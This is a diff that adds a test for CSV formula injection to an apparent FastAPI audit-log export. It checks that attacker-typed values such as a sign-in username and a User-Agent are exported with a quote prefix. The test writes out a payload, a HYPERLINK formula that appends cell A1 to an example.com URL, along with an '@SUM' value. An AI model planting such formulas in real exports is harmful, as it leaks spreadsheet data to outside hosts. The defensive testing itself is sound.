@@ -2,6 +2,8 @@
 
 from __future__ import annotations
 
+import csv
+import io
 import json
 import uuid
 from collections.abc import AsyncGenerator
@@ -208,6 +210,25 @@ async def test_a_failed_sign_in_is_recorded_with_the_address_tried(
     failed = [e for e in await _events(_engine) if e.action == "auth.sign_in.failed"]
     assert len(failed) == 1 and failed[0].target_id == "nobody@example.com"
     assert failed[0].result == AuditResult.DENY
+
+
+@pytest.mark.anyio
+async def test_the_export_shows_text_from_outside_that_starts_like_a_formula_as_text(
+    recorded_app: tuple[FastAPI, User], _engine: AsyncEngine,
+) -> None:
+    """The address typed at a failed sign-in and the browser's user agent come from anyone (ASVS 5.0 V1.2.10)."""
+    app, _admin = recorded_app
+    typed = '=HYPERLINK("https://example.com/?"&A1,"open")'
+    async with AsyncClient(
+        transport=ASGITransport(app=app), base_url="http://test", headers={"User-Agent": "@SUM(1+1)"},
+    ) as client:
+        await client.post("/api/auth/jwt/login", data={"username": typed, "password": "wrong-password-1"})
+        r = await client.get("/api/admin/audit/export.csv")
+    assert r.status_code == status.HTTP_200_OK, r.text
+    rows = list(csv.reader(io.StringIO(r.text)))
+    failed = next(row for row in rows if row[3] == "auth.sign_in.failed")
+    assert (failed[5], failed[11]) == ("'" + typed, "'@SUM(1+1)")
+    assert not any(cell.startswith(("=", "+", "-", "@")) for row in rows[1:] for cell in row)
 
 
 @pytest.mark.anyio
